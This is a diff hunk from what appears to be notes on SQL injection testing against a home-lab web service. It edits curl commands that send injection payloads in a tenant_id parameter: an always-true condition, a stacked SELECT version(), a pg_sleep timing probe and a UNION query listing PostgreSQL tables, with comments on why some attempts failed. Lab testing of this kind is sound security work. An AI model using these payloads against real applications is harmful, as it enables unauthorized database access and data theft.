@@ -73,8 +73,8 @@ curl -G --data-urlencode "tenant_id=' OR '1'='1" http://compute.home.lab:5000/do
 # Attempted enumeration
 ## Psycopg2's default behavior is to return only the first result set. Some of these were multi-statement payloads and the second statement will not have it's results printed to stdout
 ## There is no way to change the settings of psycopg2 to return multiple result sets.
-curl -G --data-urlencode "tenant_id=acme'; SELECT version();" http://compute.home.lab:5000/documents?tenant_id=acme
-curl -G --data-urlencode "tenant_id=' AND pg_sleep(5)" http://compute.home.lab:5000/documents?tenant_id=acme
+curl -G --data-urlencode "tenant_id=acme'; SELECT version();" http://compute.home.lab:5000/documents
+curl -G --data-urlencode "tenant_id=' AND pg_sleep(5)" http://compute.home.lab:5000/documents
 
 ## Postgresql structure did not permit UNION statements to be used.
-curl -G --data-urlencode "tenant_id=' UNION SELECT tablename, NULL, NULL, NULL, NULL, NULL FROM pg_tables" http://compute.home.lab:5000/documents?tenant_id=acme
+curl -G --data-urlencode "tenant_id=' UNION SELECT tablename, NULL, NULL, NULL, NULL, NULL FROM pg_tables" http://compute.home.lab:5000/documents
